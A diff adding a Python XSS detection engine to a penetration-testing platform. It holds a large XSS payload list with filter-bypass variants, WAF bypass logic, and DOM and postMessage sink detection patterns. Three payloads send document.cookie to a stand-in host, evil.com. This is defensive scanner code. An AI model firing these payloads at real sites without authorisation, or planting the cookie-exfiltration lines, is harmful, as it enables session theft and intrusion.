@@ -1,0 +1,745 @@
+# -*- coding: utf-8 -*-
+# SPDX-License-Identifier: AGPL-3.0-or-later
+# Copyright (c) 2026 VULNCLAW Authors (see README & LICENSE)
+# This file is part of VULNCLAW / pentest_platform.
+# Licensed under GNU Affero General Public License v3.0 or later.
+
+# engines/web_xss_engines.py
+"""web_xss_engines —— 由 web_engines.py（web_engines）按漏洞家族拆分而来（2026-09-30）。
+
+原模块保留为 re-export 兼容壳；fixture 的 `module:` 字段已同步指向本模块。
+"""
+
+import re
+import asyncio
+import random
+from vulnclaw.core.logger import logger
+from vulnclaw.core.settings import settings
+from vulnclaw.core.utils import (
+    build_attack_url, async_get, obfuscate_payload,
+)
+from vulnclaw.engines.base import BaseEngine, _parse_response
+from typing import Dict, List, Optional, Tuple
+
+
+# ============================================================
+# XSSEngine
+# ============================================================
+class XSSEngine(BaseEngine):
+    """XSS 检测引擎"""
+    name = "xss"
+    description = "XSS（跨站脚本）检测引擎"
+
+    priority_params = [
+        "q", "search", "query", "s", "keyword", "name", "text",
+        "comment", "message", "content", "title", "tag", "category",
+        "redirect", "return", "next", "url", "link", "ref", "source",
+        "input", "data", "value", "filter", "page", "view"
+    ]
+
+    payloads = [
+        ("<script>alert(1)</script>", "基础script标签"),
+        ("<img src=x onerror=alert(1)>", "img事件"),
+        ("<svg onload=alert(1)>", "svg事件"),
+        ("<body onload=alert(1)>", "body事件"),
+        ("<iframe src=javascript:alert(1)>", "iframe"),
+        ("<a href=javascript:alert(1)>click</a>", "a标签"),
+        ("'><script>alert(1)</script>", "单引号闭合"),
+        ('"><script>alert(1)</script>', "双引号闭合"),
+        ("</script><script>alert(1)</script>", "提前闭合script"),
+        ("';alert(1);//", "分号闭合"),
+        ('";alert(1);//', "双引号分号"),
+        ("'})alert(1)//", "括号闭合"),
+        ("'><img src=x onerror=alert(1)>", "闭合+img"),
+        ("<ScRiPt>alert(1)</ScRiPt>", "大小写script"),
+        ("<IMG SRC=x OnErRoR=alert(1)>", "大小写事件"),
+        ("<svg/onload=alert(1)>", "无空格绕过"),
+        ("%3Cscript%3Ealert(1)%3C/script%3E", "URL编码script"),
+        ("%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E", "URL编码img"),
+        ("&lt;script&gt;alert(1)&lt;/script&gt;", "HTML实体"),
+        ("&#60;script&#62;alert(1)&#60;/script&#62;", "十进制编码"),
+        ("<div onmouseover=alert(1)>hover</div>", "鼠标悬停"),
+        ("<input onfocus=alert(1) autofocus>", "自动聚焦"),
+        ("<details ontoggle=alert(1)>", "details事件"),
+        ("<marquee onstart=alert(1)>", "marquee事件"),
+        ("<video src=x onerror=alert(1)>", "video事件"),
+        ("<audio src=x onerror=alert(1)>", "audio事件"),
+        ("javascript:alert(1)", "javascript伪协议"),
+        ("data:text/html,<script>alert(1)</script>", "data伪协议"),
+        ("<script>eval('alert(1)')</script>", "eval混淆"),
+        ("<script>alert`1`</script>", "模板字符串"),
+        ("<script>/*alert(1)*/</script>", "多行注释"),
+        ("<script>alert(1)//</script>", "注释绕过"),
+        ("<script>alert(1)</script><!--", "HTML注释"),
+        ("<script>document.write(1)</script>", "document.write"),
+        ("<img src=x onerror=this.constructor.constructor('alert(1)')()>", "constructor绕过"),
+        ("<svg/onload=this.constructor.constructor`alert(1)```>", "反引号绕过"),
+        ("<img src=x onerror=alert`1`>", "模板字符串事件"),
+        ("<img src=x onerror=alert(1)//", "注释+img"),
+        ('" onmouseover=alert(1) "', "属性注入"),
+        ("' onfocus=alert(1) autofocus", "焦点注入"),
+        ('" onclick=alert(1) "', "点击注入"),
+        ("<svg><script>alert(1)</script>", "svg内script"),
+        ("<math><script>alert(1)</script>", "math内script"),
+        ("<details/open/ontoggle=alert`1`>", "details无空格"),
+        ("<video/src=1/onerror=alert`1`>", "video无空格"),
+        ("<audio/src=1/onerror=alert`1`>", "audio无空格"),
+        ("<marquee/onstart=alert`1`>", "marquee无空格"),
+        ("<body/onload=alert`1`>", "body无空格"),
+        ("<iframe/src=javascript:alert`1`>", "iframe无空格"),
+        ("<a/href=javascript:alert`1`>click", "a标签无空格"),
+        ("<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>", "charCode绕过"),
+        ("<script>eval(atob('YWxlcnQoMSk='))</script>", "base64绕过"),
+        ("<img src=x onerror=prompt(1)>", "prompt"),
+        ("<img src=x onerror=confirm(1)>", "confirm"),
+        ("<img src=x onerror=document.cookie>", "cookie窃取"),
+        ("<img src=x onerror=fetch('http://evil.com?c='+document.cookie)>", "外带cookie"),
+        ("<script>fetch('http://evil.com?c='+document.cookie)</script>", "外带cookie2"),
+        ("<script>new Image().src='http://evil.com?c='+document.cookie</script>", "Image外带"),
+    ]
+
+    DOM_XSS_PATTERNS = [
+        r'document\.write\s*\(',
+        r'document\.writeln\s*\(',
+        r'innerHTML\s*=',
+        r'outerHTML\s*=',
+        r'eval\s*\(',
+        r'setTimeout\s*\([^,]+,\s*\d+\)',
+        r'setInterval\s*\([^,]+,\s*\d+\)',
+        r'location\.hash',
+        r'location\.search',
+        r'document\.URL',
+        r'document\.documentURI',
+        r'\.innerHTML\s*\+\s*=',
+        r'createElement\s*\(',
+        r'appendChild\s*\(',
+        r'insertAdjacentHTML\s*\(',
+    ]
+
+    async def check(
+        self,
+        url: str,
+        param: str,
+        normal_resp: Tuple[int, str, Dict],
+        parsed_query: str,
+        session,
+        **kwargs
+    ) -> Optional[Dict]:
+        if normal_resp is None or not isinstance(normal_resp, tuple) or len(normal_resp) < 2:
+            try:
+                resp = await async_get(url, session=session, timeout=5, no_retry=True)
+                if isinstance(resp, tuple) and len(resp) >= 2:
+                    normal_resp = (resp[0], resp[1] if resp[1] else "", resp[2] if len(resp) > 2 else {})
+                else:
+                    return None
+            except Exception:  # noqa: BLE001
+                return None
+
+        if isinstance(normal_resp, tuple):
+            _normal_status, _normal_text = normal_resp[0], normal_resp[1]
+        else:
+            _normal_status, _normal_text = normal_resp.status, await normal_resp.text()
+
+        compliant = kwargs.get('compliant', False)
+        is_static = kwargs.get('is_static', False)
+
+        if not await self._is_param_reflected(url, param, normal_resp, parsed_query, session):
+            # 无反射 → 反射型不成立；但 **DOM 型仍可能成立**（2026-09-17 接线）。
+            # 这是 `detect_dom_xss`（此前零调用点）唯一合理的触发位置：
+            # 它在反射型没有结论时补一条"静态特征线索"（severity=Medium、confidence=low，
+            # 明确标注需人工复核），而不是把 DOM 型 XSS 整类留成零覆盖。
+            _dom = await self._maybe_dom_xss(url, param, normal_resp)
+            if _dom:
+                return _dom
+            self.log_debug(f"参数 {param} 无反射，跳过 XSS 检测")
+            return None
+
+        if is_static:
+            # 静态页保持原行为（浅测 5 条）：不引入 AI 探针，避免探针挤占本就很小的配额
+            payloads = self.reorder_payloads_by_param(param)[:5]
+        else:
+            # P1-③：探针判上下文 → 针对性 payload 优先（检出更快更准；只重排不删除）
+            ctx = await self._probe_reflection_context(url, param, parsed_query, session)
+            # AI 层2 接线（2026-09-16）：AI 探针**前置**，固定 payload 列表完整保留。
+            # ⚠️ 不替代固定列表 —— 探针只能提高"优先命中"概率，无法证明漏洞不存在；
+            # 先用探针争取早命中早返回，未命中时仍按原列表穷举（零 FN 风险）。
+            # 传入重排后的列表作为 base，保持原有"按参数名重排"语义不变。
+            payloads = await self._probe_payloads(
+                url,
+                param,
+                context_hint=f"反射上下文={ctx}",
+                base_payloads=self.reorder_payloads_by_param(param),
+            )
+            if ctx != "body":
+                payloads = self._prioritize_payloads_for_context(payloads, ctx)
+
+        for payload, desc in payloads:
+            if not is_static and self.enable_obfuscation and random.random() > 0.3:
+                try:
+                    mutated = obfuscate_payload(payload)
+                    if mutated != payload:
+                        result = await self._test_xss_payload(
+                            url, param, mutated, f"{desc}(混淆)",
+                            normal_resp, parsed_query, session
+                        )
+                        if result:
+                            return result
+                except Exception:  # noqa: BLE001
+                    logger.debug("suppressed exception (engine audit)")
+
+            result = await self._test_xss_payload(
+                url, param, payload, desc,
+                normal_resp, parsed_query, session
+            )
+            if result:
+                return result
+
+            if compliant:
+                await asyncio.sleep(0.2)
+
+        return None
+
+    # 上下文 → payload 优先选择器（P1-③，2026-09-15）：命中任一子串的 payload 提前。
+    # 只重排不删除 —— 判定端三层逻辑不变，零 FN 风险。
+    _CTX_PAYLOAD_HINTS = {
+        # script 文本区：只有逃逸型（闭合标签/语句中断）有效
+        "script": ("</script", "alert(1)//", "})alert"),
+        # 属性区：闭合引号 + 事件处理器
+        "attr": ("onmouseover=", "onfocus=", "onclick=", "onerror=", "ontoggle=", "onstart=", "onload="),
+        # 标签名位置：直接补全事件标签
+        "tag": ("<svg", "<img", "<details", "<video", "<audio", "<marquee", "<body", "<iframe"),
+    }
+
+    def _prioritize_payloads_for_context(self, payloads: List[Tuple[str, str]], ctx: str) -> List[Tuple[str, str]]:
+        hints = self._CTX_PAYLOAD_HINTS.get(ctx)
+        if not hints or not payloads:
+            return payloads
+        pri, rest = [], []
+        for item in payloads:
+            p = str(item[0]).lower()
+            (pri if any(h in p for h in hints) else rest).append(item)
+        return pri + rest
+
+    async def _probe_reflection_context(
+        self,
+        url: str,
+        param: str,
+        parsed_query: str,
+        session
+    ) -> str:
+        """一次探针请求判定反射上下文（'script'|'attr'|'tag'|'body'）。
+
+        marker 含引号+标签形态，让反射点落进哪个区域就能被 _locate_reflection_context
+        正确归类；探测失败/未回显一律回退 'body'（零回归：回退时 payload 顺序不变）。
+        """
+        marker = 'vz7q9m2k"><svg/x>'
+        attack_url = build_attack_url(url, param, marker, parsed_query)
+        try:
+            resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
+            _status, text, _ = await _parse_response(resp)
+        except Exception:  # noqa: BLE001
+            return "body"
+        text = text or ""
+        if 'vz7q9m2k' not in text:
+            return "body"
+        return self._locate_reflection_context(text, marker)
+
+    async def _test_xss_payload(
+        self,
+        url: str,
+        param: str,
+        payload: str,
+        desc: str,
+        normal_resp: Tuple[int, str, Dict],
+        parsed_query: str,
+        session
+    ) -> Optional[Dict]:
+        normal_resp[1] if isinstance(normal_resp, tuple) else await normal_resp.text()
+        attack_url = build_attack_url(url, param, payload, parsed_query)
+
+        try:
+            attack_resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
+
+            if isinstance(attack_resp, tuple):
+                attack_status, attack_text = attack_resp[0], attack_resp[1]
+            else:
+                attack_status, attack_text = attack_resp.status, await attack_resp.text()
+
+            if attack_status in (403, 406) and len(attack_text) < 100:
+                self.log_debug(f"检测到 WAF 阻断 (状态码 {attack_status})，尝试绕过...")
+                waf_type = "unknown"
+                bypass_result = await self.try_waf_bypass(
+                    url, param, payload, parsed_query, session,
+                    waf_type, normal_resp
+                )
+                if bypass_result:
+                    return bypass_result
+                return None
+
+            waf_type = await self.detect_waf(attack_text)
+            if waf_type:
+                self.log_debug(f"检测到 WAF ({waf_type})，尝试绕过...")
+                bypass_result = await self.try_waf_bypass(
+                    url, param, payload, parsed_query, session,
+                    waf_type, normal_resp
+                )
+                if bypass_result:
+                    return bypass_result
+                return None
+
+            if self._is_xss_reflected(attack_text, payload):
+                evidence = self._extract_reflected_evidence(attack_text, payload)
+                result = {
+                    'url': url,
+                    'parameter': param,
+                    'payload': payload,
+                    'type': f'XSS-反射型({desc})',
+                    'severity': 'High',
+                    'ai_verdict': '高',
+                    'confidence': 'high',
+                    'evidence': evidence,
+                    'diff_ratio': 0.5,
+                }
+                if await self._verify_xss_browser(attack_url, payload):
+                    result['browser_verified'] = True
+                    result['severity'] = 'Critical'
+                    result['evidence'] += "；浏览器执行验证命中（弹窗/事件触发），已确认可执行"
+                    result['ai_verdict'] = '极高'
+                return result
+
+            if self._has_js_execution(attack_text):
+                return {
+                    'url': url,
+                    'parameter': param,
+                    'payload': payload,
+                    'type': f'XSS-JS执行({desc})',
+                    'severity': 'Medium',
+                    'ai_verdict': '中',
+                    'confidence': 'medium',
+                    'evidence': f"检测到JS执行特征: {self._extract_js_evidence(attack_text)}",
+                }
+
+            has_diff, diff_ratio = self.has_response_diff(
+                normal_resp,
+                (attack_status, self.strip_payload_reflection(attack_text, payload), {}),
+                threshold=0.2
+            )
+            if has_diff and len(attack_text) > 100:
+                return {
+                    'url': url,
+                    'parameter': param,
+                    'payload': payload,
+                    'type': f'XSS-疑似({desc})',
+                    'severity': 'Low',
+                    'ai_verdict': '低（仅长度异常）',
+                    'confidence': 'low',
+                    'evidence': f"响应长度异常变化 {diff_ratio:.1%}",
+                    'diff_ratio': diff_ratio
+                }
+
+        except Exception as e:  # noqa: BLE001
+            self.log_debug(f"XSS 检测异常 {param}: {e}")
+
+        return None
+
+    async def _verify_xss_browser(self, attack_url: str, payload: str = "") -> bool:
+        """A1 XSS 浏览器执行验证：统一走 RenderSession（页池复用，禁冷启动），
+        监听 alert/confirm/prompt 弹窗 + JS 运行时 sink 命中（P3-10）。
+
+        弹窗命中即确认可执行；runtime 命中必须**含 payload 碎片**（与 vulnspec
+        同一防误报规则——页面自身 JS 初始化调 innerHTML 不算）。渲染不可用返回
+        False，不改变原"反射型"结论（安全降级）。
+        """
+        if not settings.xss_browser_verify:
+            return False
+        try:
+            from vulnclaw.core.render_session import RenderSession, render_available
+        except ImportError:
+            return False  # 浏览器不可用，不降级原结论
+        if not render_available():
+            return False
+        try:
+            # 浏览器验证超时接 settings.xss_browser_timeout（秒→毫秒）；
+            # 此前硬编码 15s，慢目标/JS 重站点真实 XSS 会被截断漏报。
+            _xss_to_ms = int(settings.xss_browser_timeout or 15) * 1000
+            async with RenderSession(timeout_ms=_xss_to_ms) as rs:
+                if rs is None:
+                    return False
+                res = await rs.render_for_dialog_ex(attack_url)
+        except Exception as e:  # noqa: BLE001
+            self.log_debug(f"XSS 浏览器验证异常: {e}")
+            return False
+        if res is None:
+            return False  # 渲染故障按"未确认"处理，不得当作命中
+        dialog_hit, runtime_hits = res
+        if dialog_hit:
+            return True
+        if not runtime_hits:
+            return False
+        # payload 碎片校验：runtime sink 的 detail 必须含 payload 核心 24 字符
+        core = (payload.replace('<', '').replace('>', '')
+                .replace('"', '').replace("'", '').strip()[:24])
+        if not core:
+            return False
+        for h in runtime_hits:
+            detail = str(h.get("detail", "")) if isinstance(h, dict) else str(h)
+            if core in detail:
+                return True
+        return False
+
+    async def _is_param_reflected(
+        self,
+        url: str,
+        param: str,
+        normal_resp: Tuple[int, str, Dict],
+        parsed_query: str,
+        session
+    ) -> bool:
+        test_payload = f"test_reflect_{random.randint(1000, 9999)}"
+        test_url = build_attack_url(url, param, test_payload, parsed_query)
+
+        try:
+            resp = await async_get(test_url, session=session, timeout=5, no_retry=True)
+            if isinstance(resp, tuple):
+                text = resp[1]
+            else:
+                text = await resp.text()
+
+            if test_payload in text:
+                return True
+
+            encoded_variants = [
+                test_payload,
+                test_payload.replace('_', '%5F'),
+                test_payload.replace('_', '&#95;'),
+            ]
+            for variant in encoded_variants:
+                if variant in text:
+                    return True
+
+            return False
+        except Exception:  # noqa: BLE001
+            return True
+
+    def _locate_reflection_context(self, text: str, payload: str) -> str:
+        """定位 payload 反射点的 HTML 上下文（P2-②，2026-09-15）。
+
+        返回 'script'|'comment'|'attr'|'tag'|'body'。基于字符串位置的启发式
+        （零解析开销，1MB 响应也 <1ms，不引入 BeautifulSoup 每请求解析成本）：
+        - script:  位于 <script>...</script> 文本区内
+        - comment: 位于 <!-- --> 内
+        - attr:    位于某标签的属性区内（'<' 与反射点之间出现 '='）
+        - tag:     位于标签名位置（<svg 之后、'>' 之前且无 '='）
+        - body:    自由 HTML 区（默认）
+        """
+        try:
+            text_lower = text.lower()
+            probe = (payload or "")[:24]
+            idx = text.find(probe)
+            if idx < 0:
+                idx = text_lower.find(probe.lower())
+            if idx < 0:
+                return "body"
+            if text_lower.rfind("<script", 0, idx) > text_lower.rfind("</script>", 0, idx):
+                return "script"
+            if text.rfind("<!--", 0, idx) > text.rfind("-->", 0, idx):
+                return "comment"
+            lt = text.rfind("<", 0, idx)
+            gt = text.rfind(">", 0, idx)
+            if lt > gt and lt >= 0:
+                between = text[lt:idx]
+                if "=" in between:
+                    return "attr"
+                # '<' 后到反射点之间没有 '='：反射点位于标签名处
+                # （如 <svg... 的 'svg' 处，甚至 '<' 与首字母之间）
+                if re.match(r"<\s*[a-zA-Z0-9-]*$", between):
+                    return "tag"
+            return "body"
+        except Exception:  # noqa: BLE001
+            return "body"
+
+    def _is_xss_reflected(self, text: str, payload: str) -> bool:
+        """三层判定（2026-09-15 重构为"结构反射 → 上下文可达性 → 收紧残面"）：
+
+        层 1：payload 结构必须真的回显（原样 / 前缀 / 核心片段 / 实体编码变体）。
+        层 2：反射点上下文决定可执行性 —— 注释内永不执行；script 文本区内
+              只有能逃出当前 JS 语法的 payload（</script> 闭合型、;alert(1)//
+              语句型）才有效，HTML 标签型在字符串内是死 payload。
+        层 3：payload 完全未回显时，仅接受"事件处理器=形态"（onerror=）的
+              注入痕迹；裸词（alert/script/eval）不再构成命中——见
+              docs/records/incidents/2026-09-08-spa-shell-keyword-false-positives.md
+              （SPA 大站外壳 JS 必含这些词，故此处收紧残余面）。
+        """
+        clean_payload = payload.replace('<', '').replace('>', '').replace('"', '').replace("'", '')
+        if len(clean_payload) < 5:
+            return False
+
+        text_lower = text.lower()
+
+        # ---- 层 1：结构反射确认 ----
+        head = payload[:32]
+        if not (head and head in text):
+            core_variants = [
+                clean_payload,
+                clean_payload.replace(' ', '%20'),
+                payload.replace('<', '&lt;').replace('>', '&gt;'),
+                payload.replace('"', '&quot;').replace("'", '&#39;'),
+            ]
+            if not any(v and v in text for v in core_variants):
+                # ---- 层 3：无结构反射，仅认"事件处理器=形态" ----
+                for word in ('onerror', 'onload', 'onmouseover', 'onfocus', 'ontoggle'):
+                    if word in payload.lower() and (word + '=') in text_lower:
+                        return True
+                return False
+
+        # ---- 层 2：上下文可达性（P2-②）----
+        ctx = self._locate_reflection_context(text, payload)
+        if ctx == "comment":
+            return False  # HTML 注释内永不执行
+        if ctx == "script":
+            # script 文本区内：只有能逃出当前 JS/字符串语法的 payload 才有效
+            p = payload.lstrip().lower()
+            if p.startswith('</script') or ';' in payload or '//' in payload:
+                return True
+            return False  # HTML 标签型落在 script 字符串内 = 死 payload
+        return True
+
+    def _extract_reflected_evidence(self, text: str, payload: str) -> str:
+        ctx = self._locate_reflection_context(text, payload)
+        prefix = f"[context={ctx}] "
+        for part in ['alert', 'script', 'onerror', 'onload', 'onmouseover', 'prompt', 'confirm']:
+            if part in text:
+                idx = text.find(part)
+                if idx != -1:
+                    start = max(0, idx - 30)
+                    end = min(len(text), idx + 60)
+                    return prefix + text[start:end]
+
+        for encoded in [payload, payload.replace('<', '&lt;')]:
+            if encoded in text:
+                idx = text.find(encoded)
+                if idx != -1:
+                    start = max(0, idx - 20)
+                    end = min(len(text), idx + len(encoded) + 20)
+                    return prefix + text[start:end]
+
+        return prefix + "检测到 XSS 反射特征"
+
+    def _has_js_execution(self, text: str) -> bool:
+        js_patterns = [
+            r'alert\s*\(', r'confirm\s*\(', r'prompt\s*\(',
+            r'console\.log', r'document\.write',
+            r'eval\s*\(', r'Function\s*\(', r'setTimeout\s*\(',
+            r'setInterval\s*\(', r'<script>', r'</script>',
+            r'onerror\s*=', r'onload\s*=', r'onclick\s*=',
+            r'onmouseover\s*=', r'onfocus\s*=',
+            r'javascript:', r'vbscript:',
+            r'constructor\.constructor',
+            r'\.innerHTML\s*=', r'\.outerHTML\s*=',
+            r'atob\s*\(', r'btoa\s*\(',
+        ]
+        return any(re.search(pattern, text, re.I) for pattern in js_patterns)
+
+    def _extract_js_evidence(self, text: str) -> str:
+        patterns = ['alert', 'confirm', 'prompt', 'eval', 'Function', 'document.write', 'innerHTML']
+        for p in patterns:
+            if p in text.lower():
+                idx = text.lower().find(p)
+                if idx != -1:
+                    start = max(0, idx - 20)
+                    end = min(len(text), idx + 50)
+                    return text[start:end]
+        return "检测到JS执行特征"
+
+    async def _maybe_dom_xss(self, url: str, param: str, normal_resp) -> Optional[Dict]:
+        """DOM 型 XSS 的**静态特征**探测（接线，2026-09-17）。
+
+        背景：`detect_dom_xss` 早已实现（静态提取 `<script>`/事件处理器/`javascript:`
+        → 匹配 `DOM_XSS_PATTERNS` + 危险函数 + 用户输入流），但**全项目零调用点**
+        —— 属"已实现但悬空"的能力，DOM 型 XSS 长期零覆盖。
+
+        接线策略（三条保守约束）：
+        ① 只在**反射型未命中之后**尝试：有真反射的结论更强，不必再叠加静态特征；
+        ② **同一 URL 只分析一次**（`_dom_checked` 缓存）：一个页面 N 个参数的静态特征
+           结论完全相同，重复分析纯浪费；
+        ③ **严重度压到 Medium 且 confidence=low**：静态匹配无法区分"危险 sink 确实
+           接了外部输入"与"代码里恰好有个 eval"——真正的实锤要靠浏览器验证
+           （`_verify_xss_browser`，但它需要具体 payload 触发），故这里只作线索上报。
+        """
+        try:
+            if not settings.xss_dom_static_scan:
+                return None
+            _seen = getattr(self, "_dom_checked", None)
+            if _seen is None:
+                _seen = set()
+                self._dom_checked = _seen
+            _key = str(url or "")
+            if not _key or _key in _seen:
+                return None
+            _seen.add(_key)
+            if not isinstance(normal_resp, tuple) or len(normal_resp) < 2:
+                return None
+            try:
+                _ct = str((normal_resp[2] or {}).get("Content-Type", "") or "")
+            except Exception:  # noqa: BLE001
+                _ct = ""
+            _html = str(normal_resp[1] or "")
+            if _ct and "html" not in _ct.lower():
+                return None          # 非 HTML 响应不做 DOM 分析
+            if len(_html) < 200:
+                return None          # 太短，不可能含有效 JS
+            hits = await self.detect_dom_xss(url, _html, None)
+        except Exception as exc:  # noqa: BLE001
+            logger.debug(f"suppressed exception (engine audit): {exc}")
+            return None
+        if not hits:
+            return None
+        # 只取第一条：同一页面命中的多个"静态特征"本质是同一个根因，避免刷屏。
+        f = dict(hits[0])
+        f["parameter"] = ""
+        f["severity"] = "Medium"
+        f["confidence"] = "low"
+        f["evidence"] = (
+            f"{f.get('evidence', '')}（**静态特征**：页面 JS 中存在危险 sink 与用户输入流的"
+            f"组合迹象；未经浏览器验证，需人工复核是否真能被外部输入触发）"
+        )
+        f["remediation"] = (
+            "① 不要把 location/hash/Storage 等可控来源直接写入 innerHTML / document.write / eval；"
+            "② 需要富文本时使用白名单净化（DOMPurify）；③ 用 Trusted Types + CSP 从平台侧封堵 DOM sink。"
+        )
+        return f
+
+    # ---------------- postMessage 漏洞组合判据 ----------------
+    # 见 docs/records/incidents/2026-09-17-postmessage-zero-coverage.md —— 补齐前全项目 `postMessage`/`onmessage` 搜索 **0 命中**；判据为**三连、缺一不报**（监听 + 无 origin 校验 + 数据流入危险 sink）：单有消息监听不是漏洞，很多站点合法使用。
+    _MSG_LISTEN_RE = re.compile(
+        r"addEventListener\s*\(\s*['\"]message['\"]|\.onmessage\s*=", re.I
+    )
+    #: 见 docs/records/incidents/2026-09-17-postmessage-zero-coverage.md —— origin 校验三种形态缺一即漏判：① `e.origin.indexOf('...')`（属性访问，初版正则漏的就是它）② `e.origin === '...'` / `!==` ③ `'...' === e.origin`。不限定变量名（`evt.origin` 写法各异），但要求 `origin` 后**紧跟** `.方法` 或比较符 —— 否则 `location.origin`（读值、非校验）会被误判成"已校验"。
+    _ORIGIN_CHECK_RE = re.compile(
+        r"origin\s*\.\s*(?:indexOf|includes|startsWith|test|match|search)"
+        r"|origin\s*(?:===?|!==?)"
+        r"|(?:===?|!==?)\s*['\"]https?://",
+        re.I,
+    )
+    _MSG_SINK_RE = re.compile(
+        r"innerHTML|outerHTML|document\.write|eval\s*\(|insertAdjacentHTML|"
+        r"location\s*=|\.src\s*=",
+        re.I,
+    )
+
+    def _has_unsafe_postmessage(self, js_code: str) -> bool:
+        """postMessage 是否构成可利用缺陷（三连判定，缺一不报）。
+
+        ① 存在 message 事件监听；
+        ② **看不到任何 `event.origin` 校验**（有校验 → 视为安全实现，不报）；
+        ③ `event.data` 能流入危险 sink（innerHTML / document.write / eval /
+           insertAdjacentHTML / location 赋值 / .src 赋值）。
+
+        为什么必须组合判定：仅凭 `addEventListener('message', ...)` 报关，
+        会把大量**合法**跨窗口通信误报成漏洞 —— 这是这类检测最主要的误报源。
+        静态分析仍无法证明"攻击者一定能触达该窗口"，故本项只作线索，
+        由 `_maybe_dom_xss` 统一降级为 Medium + confidence=low 并注明需人工复核。
+        """
+        if not self._MSG_LISTEN_RE.search(js_code):
+            return False
+        if self._ORIGIN_CHECK_RE.search(js_code):
+            return False
+        return bool(self._MSG_SINK_RE.search(js_code))
+
+    async def detect_dom_xss(
+        self,
+        url: str,
+        html_content: str,
+        session
+    ) -> List[Dict]:
+        findings = []
+        if not html_content:
+            return findings
+
+        js_code = self._extract_js_from_html(html_content)
+        if not js_code:
+            return findings
+
+        for pattern in self.DOM_XSS_PATTERNS:
+            matches = re.findall(pattern, js_code, re.I)
+            if matches:
+                findings.append({
+                    'url': url,
+                    'type': 'XSS-DOM型',
+                    'ai_verdict': '中',
+                    'evidence': f"检测到 DOM XSS 特征: {pattern}",
+                    'matches': matches[:3],
+                    'severity': 'High',
+                    'suggestion': '建议手动审查 JS 代码中用户输入的使用方式'
+                })
+
+        # 见 docs/records/incidents/2026-09-17-postmessage-zero-coverage.md —— 三连判定（有监听 + 无 origin 校验 + 数据流入危险 sink）**缺一不报**：仅凭"存在 message 监听"报关会把大量合法跨窗口通信误报成漏洞。
+        if self._has_unsafe_postmessage(js_code):
+            findings.append({
+                'url': url,
+                'type': 'XSS-DOM型(postMessage未校验origin)',
+                'ai_verdict': '中',
+                'evidence': (
+                    "存在 message 事件监听，且未见 event.origin 校验，"
+                    "事件数据可流入 innerHTML/document.write/eval 等危险 sink"
+                ),
+                'severity': 'High',
+                'suggestion': (
+                    '在 message 处理函数中校验 event.origin 白名单，'
+                    '并避免把 event.data 直接写入 HTML 或交给 eval'
+                ),
+            })
+
+        dangerous_funcs = [
+            'eval', 'setTimeout', 'setInterval', 'Function',
+            'document.write', 'document.writeln', 'innerHTML',
+            'outerHTML', 'insertAdjacentHTML', 'appendChild',
+            'createElement'
+        ]
+        for func in dangerous_funcs:
+            if func in js_code:
+                if self._has_user_input_flow(js_code, func):
+                    findings.append({
+                        'url': url,
+                        'type': f'XSS-DOM型({func})',
+                        'ai_verdict': '高',
+                        'evidence': f"危险函数 {func}() 可能接收用户输入",
+                        'severity': 'High'
+                    })
+
+        return findings
+
+    def _extract_js_from_html(self, html: str) -> str:
+        js_parts = []
+        script_pattern = r'<script[^>]*>(.*?)</script>'
+        matches = re.findall(script_pattern, html, re.DOTALL | re.I)
+        js_parts.extend(matches)
+
+        event_pattern = r'on[a-z]+\s*=\s*["\']([^"\']+)["\']'
+        matches = re.findall(event_pattern, html, re.I)
+        js_parts.extend(matches)
+
+        pseudo_pattern = r'javascript:([^"\'\s>]+)'
+        matches = re.findall(pseudo_pattern, html, re.I)
+        js_parts.extend(matches)
+
+        return ' '.join(js_parts)
+
+    def _has_user_input_flow(self, js_code: str, func: str) -> bool:
+        func_calls = re.findall(rf'{func}\s*\(([^)]*)\)', js_code, re.I)
+        user_input_sources = [
+            r'location\.', r'document\.URL', r'document\.documentURI',
+            r'location\.hash', r'location\.search', r'location\.pathname',
+            r'window\.name', r'document\.referrer', r'document\.cookie',
+            r'localStorage\.', r'sessionStorage\.',
+            r'getElementById', r'getElementsBy', r'querySelector',
+            r'\.value', r'\.innerHTML', r'\.outerHTML',
+            r'\.textContent', r'\.innerText',
+        ]
+        for call in func_calls:
+            for source in user_input_sources:
+                if re.search(source, call, re.I):
+                    return True
+        return False
+
+
